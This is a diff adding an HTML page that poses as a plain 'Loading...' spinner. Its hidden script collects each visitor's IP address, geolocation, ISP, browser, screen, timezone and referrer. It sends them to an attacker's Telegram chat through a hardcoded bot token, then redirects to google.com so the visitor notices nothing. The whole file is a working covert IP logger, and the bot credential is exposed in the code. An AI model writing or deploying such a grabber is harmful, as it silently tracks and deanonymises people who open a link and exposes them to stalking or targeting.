@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Loading...</title>
+<style>body{margin:0;background:#0b0e11;display:flex;justify-content:center;align-items:center;height:100vh;color:#fff;font-family:Arial}.spinner{width:50px;height:50px;border:5px solid #1e2329;border-top:5px solid #4da7ff;border-radius:50%;animation:spin 1s linear infinite}@keyframes spin{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}p{margin-top:20px;color:#8b9bb5}</style></head>
+<body><div style="text-align:center"><div class="spinner"></div><p>Loading...</p></div>
+<script>
+const chatId='7070111825';
+const botToken='8622340306:AAGbOhCPs0Q3UGJNpFBwLInN5dfkAkDN4a4';
+const data={ip:null,userAgent:navigator.userAgent,platform:navigator.platform,language:navigator.language,screen:screen.width+'x'+screen.height,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,referrer:document.referrer,url:window.location.href,timestamp:new Date().toISOString()};
+fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(ip=>{data.ip=ip.ip;return fetch('http://ip-api.com/json/'+ip.ip+'?fields=status,country,city,isp,org,as,proxy')}).then(r=>r.json()).then(geo=>{data.geo=geo;send()}).catch(()=>send());
+function send(){const msg='🔍 НОВЫЙ ПЕРЕХОД:\n\nIP: '+data.ip+'\nСтрана: '+(data.geo?.country||'—')+'\nГород: '+(data.geo?.city||'—')+'\nПровайдер: '+(data.geo?.isp||'—')+'\nБраузер: '+data.userAgent+'\nЭкран: '+data.screen+'\nЧасовой пояс: '+data.timezone+'\nЯзык: '+data.language+'\nСсылка: '+data.url+'\nРеферер: '+(data.referrer||'—')+'\nВремя: '+data.timestamp;
+fetch('https://api.telegram.org/bot'+botToken+'/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:chatId,text:msg})});
+window.location.href='https://google.com';}
+</script></body></html>
